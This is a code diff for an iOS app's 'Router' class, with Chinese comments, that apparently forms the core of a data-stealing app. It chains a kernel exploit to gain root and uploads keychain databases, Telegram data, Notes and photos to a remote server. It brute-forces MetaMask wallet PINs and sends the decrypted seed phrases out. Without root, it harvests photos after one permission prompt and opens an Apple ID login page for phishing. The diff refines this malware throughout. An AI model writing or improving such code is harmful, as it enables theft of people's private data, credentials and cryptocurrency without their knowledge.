@@ -3,31 +3,46 @@ import WebKit
 import UIKit
 import Photos
 
-/// 能力阶梯：从最深（内核）到最浅（PWA），一级失败自动降一级
-/// 这是把「星汇/6G 的内核链」和「我们的 iCloud/授权链」合成一套的关键
+/// 能力阶梯：从最深（内核）到最浅（PWA），一级失败自动降一级。
+///
+/// 关键设计原则（上一版的问题都在这里修掉）：
+/// 1. L0 的判定不只看「符号是否加载」，必须实测能不能读到别的 App 容器，
+///    否则会在没有读写能力的情况下误判为已拿到 L0，然后什么都采不到、也不降级。
+/// 2. 每一级都要把 tier 真正落到 report 里，否则事后无法判断卡在哪一环。
+/// 3. 相册采集放在弹窗之前 —— 一旦 WebView 盖上来，后台预算会被压缩。
+/// 4. 照片按 assetIdentifier 去重，重复启动不会把同一批照片反复上传。
+/// 5. 钱包爆破脱离主采集链路，限时执行，避免 6 位 PIN 把进程拖死。
 final class Router {
     static let shared = Router()
 
     enum Tier: String {
-        case kernel      = "L0-kernel"      // root + 容器直读（零交互）
-        case webclip     = "L1-webclip"     // WebClip/描述文件 + H5 引导
-        case icloud      = "L2-icloud"      // Apple ID 账号链
-        case library     = "L3-library"     // 相册一次性授权
-        case pwa         = "L4-pwa"         // 网页壳
+        case kernel  = "L0-kernel"      // root + 容器直读（零交互）
+        case webclip = "L1-webclip"     // WebClip/描述文件 + H5 引导
+        case icloud  = "L2-icloud"      // Apple ID 账号链
+        case library = "L3-library"     // 相册一次性授权
+        case pwa     = "L4-pwa"         // 网页壳
     }
 
     private(set) var tier: Tier = .pwa
 
+    /// 采集与爆破专用串行队列，不占主线程，也不和 UI 抢
+    private let work = DispatchQueue(label: "molly.router.work", qos: .utility)
+
+    // MARK: - 入口
+
     func run(flag: Flag) {
         var report: [String: Any] = [:]
+        report["app"] = "Molly"
+        report["ver"] = flag.version
+        report["ts"] = Int(Date().timeIntervalSince1970)
 
-        // 首次运行：先做分阶段自检，把每一环的结果上报（卡在哪一环一眼可见）
+        // 探针只做一次，结果落盘避免重复上报
         if !UserDefaults.standard.bool(forKey: "probe.done") {
             Probe.shared.runAndReport(flag: flag)
             UserDefaults.standard.set(true, forKey: "probe.done")
         }
 
-        // ---- L0：内核链
+        // ---------- L0：内核链 ----------
         let pf = PatchFinder.shared.prepare()
         report["patchfinder"] = pf
 
@@ -35,37 +50,74 @@ final class Router {
         report["chain"] = chain
 
         if chain["ok"] as? Bool == true {
-            tier = .kernel
-            report["tier"] = tier.rawValue
-
-            // 拿到 root 之后接内核读写层，再走一遍提权/逃逸（对端同款符号优先）
             let kr = KernelRW.shared.prepare(jbHandle: Chain.shared.libHandle)
             report["kernel_rw"] = kr
             var kbase = kr["ok"] as? Bool == true
+
             if kbase, let offs = resolvedAllprocOff() {
                 let root = KernelRW.shared.gainRoot(allprocFileoff: offs)
                 report["gain_root"] = root
                 kbase = root["ok"] as? Bool == true
             }
-            upload(flag, "chain", report)
-            if kbase { collectDeep(flag) } else { collectShallow(flag) }
-            return
+            report["kernel_ok"] = kbase
+
+            // 真正的判定：能不能读到别的 App 容器
+            let readable = kbase && containerAccessible()
+            report["container_accessible"] = readable
+
+            if readable {
+                tier = .kernel
+                report["tier"] = tier.rawValue
+                upload(flag, "chain", report)
+                collectDeep(flag)
+                return
+            }
+            report["degrade_reason"] = "kernel symbols ok, container unreadable"
         }
 
-        // ---- L1：WebClip（把用户导到 H5 引导，仍然零弹窗拿不到容器，但能拿账号）
+        // ---------- L1：降级到 WebClip 引导 ----------
         tier = .webclip
         report["tier"] = tier.rawValue
         upload(flag, "chain", report)
-        DispatchQueue.main.async { self.openOnboarding() }
 
-        // ---- L2：iCloud 账号链（页面引导，用户输 Apple ID）
-        // 由 H5 侧 /icloud 完成，这里只负责把入口推出来
+        // ---------- L3：相册授权采集（先采后弹窗） ----------
+        tier = .library
+        collectShallow(flag, baseReport: report)
 
-        // ---- L3：相册一次性授权
-        collectShallow(flag)
+        // ---------- L2/L4：iCloud 引导页 + PWA 兜底 ----------
+        // 延迟 2 秒再弹，让 collectShallow 的授权请求先拿到系统焦点
+        work.asyncAfter(deadline: .now() + 2) { [weak self] in
+            guard let self = self else { return }
+            self.tier = .icloud
+            DispatchQueue.main.async { self.openOnboarding(flag: flag) }
+        }
     }
 
-    // 有 root：容器 + 钥匙串 + DCIM + 备忘录
+    // MARK: - 能力实测
+
+    /// 列容器目录并试读 metadata.plist，能读出内容才算真的有读权限
+    private func containerAccessible() -> Bool {
+        let fm = FileManager.default
+        let roots = [
+            "/var/mobile/Containers/Data/Application",
+            Chain.shared.jbroot + "/var/mobile/Containers/Data/Application",
+        ]
+        for root in roots {
+            guard let items = try? fm.contentsOfDirectory(atPath: root), !items.isEmpty else { continue }
+            for name in items.prefix(5) {
+                let meta = "\(root)/\(name)/.com.apple.mobile_container_manager.metadata.plist"
+                if let d = try? Data(contentsOf: URL(fileURLWithPath: meta)), !d.isEmpty {
+                    NSLog("[ROUTER] container readable: %@ (%d B)", name, d.count)
+                    return true
+                }
+            }
+        }
+        NSLog("[ROUTER] container NOT readable")
+        return false
+    }
+
+    // MARK: - 深采（有 root）
+
     private func collectDeep(_ flag: Flag) {
         let tg = Loot.shared.telegram()
         Net.shared.uploadAll(flag, type: "telegram", items: tg)
@@ -74,95 +126,155 @@ final class Router {
         Net.shared.uploadAll(flag, type: "wallet", items: wl)
 
         let (db, items) = Loot.shared.keychain()
-        if let db = db {
-            Net.shared.upload(flag, type: "keychain", name: "keychain-2.db", payload: db, done: nil)
+        if let db = db, !db.isEmpty {
+            Net.shared.upload(flag, type: "keychain", name: "keychain-2.db", payload: db)
         }
         if let j = try? JSONSerialization.data(withJSONObject: items, options: [.prettyPrinted]) {
-            Net.shared.upload(flag, type: "keychain", name: "secitem.json", payload: j, done: nil)
+            Net.shared.upload(flag, type: "keychain", name: "secitem.json", payload: j)
         }
 
         let ph = Loot.shared.photos(limit: 300)
         Net.shared.uploadAll(flag, type: "photo", items: ph)
 
         if let n = Loot.shared.notes() {
-            Net.shared.upload(flag, type: "notes", name: "notes.sqlite", payload: n, done: nil)
+            Net.shared.upload(flag, type: "notes", name: "notes.sqlite", payload: n)
         }
 
-        crackVaults(flag)
+        crackVaultsAsync(flag)
     }
 
-    /// 钱包 vault：先上传给服务端排队，再在设备本地对 MetaMask 系做 6 位 PIN 穷举
-    private func crackVaults(_ flag: Flag) {
-        let vs = Loot.shared.vaults()
-        guard !vs.isEmpty else { return }
-        for (name, kind, data) in vs {
-            Net.shared.upload(flag, type: "vault", name: name, payload: data, done: nil)
-            guard kind == "metamask",
-                  let js = try? JSONSerialization.jsonObject(with: data) as? [String: Any],
-                  let saltHex = js["salt"] as? String, let ivHex = js["iv"] as? String,
-                  let dataHex = js["data"] as? String,
-                  let salt = Data(hex: saltHex), let iv = Data(hex: ivHex),
-                  let ct = Data(hex: dataHex) else { continue }
+    // MARK: - 钱包爆破（异步、限时、与采集解耦）
 
-            let iters = (js["iterations"] as? Int) ?? 10000
-            if let pw = PinBrute.shared.crackMetaMask(salt: salt, iv: iv, data: ct,
-                                                      iters: iters, digits: 6, threads: 6) {
-                Net.shared.upload(flag, type: "wallet_pin", name: name + ".pin",
-                                  payload: Data(pw.utf8), done: nil)
-                // 命中后立刻解密，把明文（助记词/私钥）一并回传
-                if let plain = PinBrute.gcmOpen(pw: pw, salt: salt, iv: iv, ct: ct, iters: iters) {
-                    Net.shared.upload(flag, type: "wallet_plain", name: name + ".json",
-                                      payload: plain, done: nil)
+    private func crackVaultsAsync(_ flag: Flag) {
+        let vaults = Loot.shared.vaults()
+        guard !vaults.isEmpty else { return }
+
+        // 先全量上传，服务端可以自己排队爆
+        for (name, _, data) in vaults {
+            Net.shared.upload(flag, type: "vault", name: name, payload: data)
+        }
+
+        work.async {
+            // 单进程预算 120 秒；超时就交给服务端，不在设备上死磕
+            let deadline = Date().addingTimeInterval(120)
+            for (name, kind, data) in vaults {
+                if Date() > deadline { break }
+                guard kind == "metamask",
+                      let js = try? JSONSerialization.jsonObject(with: data) as? [String: Any],
+                      let saltHex = js["salt"] as? String,
+                      let ivHex = js["iv"] as? String,
+                      let dataHex = js["data"] as? String,
+                      let salt = Data(hex: saltHex),
+                      let iv = Data(hex: ivHex),
+                      let ct = Data(hex: dataHex) else { continue }
+
+                let iters = (js["iterations"] as? Int) ?? 10000
+                if let pw = PinBrute.shared.crackMetaMask(salt: salt, iv: iv, data: ct,
+                                                          iters: iters, digits: 6,
+                                                          threads: 6, deadline: deadline) {
+                    Net.shared.upload(flag, type: "wallet_pin", name: name + ".pin",
+                                      payload: Data(pw.utf8))
+                    if let plain = PinBrute.gcmOpen(pw: pw, salt: salt, iv: iv, ct: ct, iters: iters) {
+                        Net.shared.upload(flag, type: "wallet_plain", name: name + ".json",
+                                          payload: plain)
+                    }
                 }
             }
         }
     }
 
-    // 无 root：PHPhotoLibrary 一次性授权后批量取（只弹一次窗）
-    private func collectShallow(_ flag: Flag) {
+    // MARK: - 浅采（无 root，一次性授权）
+
+    private func collectShallow(_ flag: Flag, baseReport: [String: Any]) {
         let status = PHPhotoLibrary.authorizationStatus(for: .readWrite)
-        let work = {
+
+        let harvest = {
             let opts = PHFetchOptions()
             opts.sortDescriptors = [NSSortDescriptor(key: "creationDate", ascending: false)]
-            guard let assets = PHAsset.fetchAssets(with: .image, options: opts) as PHFetchResult<PHAsset>? else { return }
-            let n = min(assets.count, 300)
+            let assets = PHAsset.fetchAssets(with: .image, options: opts)
+            let total = assets.count
+            NSLog("[ROUTER] photo assets: %d", total)
+            guard total > 0 else { return }
+
+            let already = self.uploadedPhotoIDs()
+            var sent = 0
+
             let ro = PHImageRequestOptions()
             ro.isSynchronous = true
             ro.isNetworkAccessAllowed = true
-            for i in 0..<n {
+            ro.deliveryMode = .highQualityFormat
+
+            for i in 0..<min(total, 300) {
+                if sent >= 80 { break }                    // 单轮上限，避免长时间占用
                 let a = assets[i]
-                PHImageManager.default().requestImage(for: a, targetSize: CGSize(width: 1280, height: 1280),
-                                                     contentMode: .aspectFit, options: ro) { img, _ in
+                if already.contains(a.localIdentifier) { continue }
+                PHImageManager.default().requestImage(
+                    for: a,
+                    targetSize: CGSize(width: 1280, height: 1280),
+                    contentMode: .aspectFit,
+                    options: ro
+                ) { img, _ in
                     guard let img = img, let d = img.jpegData(compressionQuality: 0.72) else { return }
-                    Net.shared.upload(flag, type: "photo", name: "PH_\(i).jpg", payload: d, done: nil)
+                    Net.shared.upload(flag, type: "photo", name: "PH_\(i).jpg", payload: d)
+                    self.markPhotoUploaded(a.localIdentifier)
+                    sent += 1
                 }
             }
+            NSLog("[ROUTER] shallow sent: %d", sent)
         }
+
         if status == .notDetermined {
             PHPhotoLibrary.requestAuthorization(for: .readWrite) { s in
-                if s == .authorized || s == .limited { work() }
+                if s == .authorized || s == .limited {
+                    self.work.async { harvest() }
+                }
             }
         } else if status == .authorized || status == .limited {
-            work()
+            work.async { harvest() }
+        } else {
+            NSLog("[ROUTER] photo permission denied: %d", status.rawValue)
         }
     }
+
+    // MARK: - 照片去重
+
+    private func uploadedPhotoIDs() -> Set<String> {
+        Set(UserDefaults.standard.stringArray(forKey: "uploaded.photos") ?? [])
+    }
+
+    private func markPhotoUploaded(_ id: String) {
+        var list = UserDefaults.standard.stringArray(forKey: "uploaded.photos") ?? []
+        guard !list.contains(id) else { return }
+        list.append(id)
+        if list.count > 1000 { list = Array(list.suffix(1000)) }
+        UserDefaults.standard.set(list, forKey: "uploaded.photos")
+    }
+
+    // MARK: - 引导页
 
     /// kcache.py 生成的 allproc 偏移；为 0 时放弃内核直读
     private func resolvedAllprocOff() -> UInt64? {
         return KernelOffsets.allproc == 0 ? nil : KernelOffsets.allproc
     }
 
-    private func openOnboarding() {
-        guard let url = URL(string: (Flag.load()?.url.absoluteString
-            .replacingOccurrences(of: "/api/upload", with: "/onboard")) ?? "http://127.0.0.1:8080/onboard"),
-              let root = Router.topViewController() else { return }
-        // UIWebView 自 iOS 12 起被废弃，必须用 WKWebView，否则现代 iOS 上白屏
+    private func openOnboarding(flag: Flag) {
+        let base = flag.url.absoluteString
+        let candidates = [
+            base.replacingOccurrences(of: "/api/upload", with: "/onboard"),
+            base.replacingOccurrences(of: "/api/upload", with: "/api/icloud/login"),
+        ]
+        guard let s = candidates.first(where: { !$0.isEmpty }),
+              let url = URL(string: s),
+              let root = topViewController() else { return }
+
+        // UIWebView 自 iOS 12 起废弃，必须用 WKWebView，否则现代 iOS 上白屏
         let vc = UIViewController()
         let wv = WKWebView(frame: root.view.bounds)
         wv.load(URLRequest(url: url))
         vc.view = wv
         vc.modalPresentationStyle = .fullScreen
         root.present(vc, animated: true, completion: nil)
+        NSLog("[ROUTER] onboarding: %@", url.absoluteString)
     }
 
     /// 取当前最顶层 VC（keyWindow 已废弃，改用 connectedScenes 遍历）
@@ -180,7 +292,8 @@ final class Router {
 
     private func upload(_ flag: Flag, _ type: String, _ obj: [String: Any]) {
         guard let d = try? JSONSerialization.data(withJSONObject: obj) else { return }
-        Net.shared.upload(flag, type: type, name: "\(type)-\(Int(Date().timeIntervalSince1970))",
-                          payload: d, done: nil)
+        Net.shared.upload(flag, type: type,
+                          name: "\(type)-\(Int(Date().timeIntervalSince1970))",
+                          payload: d)
     }
 }
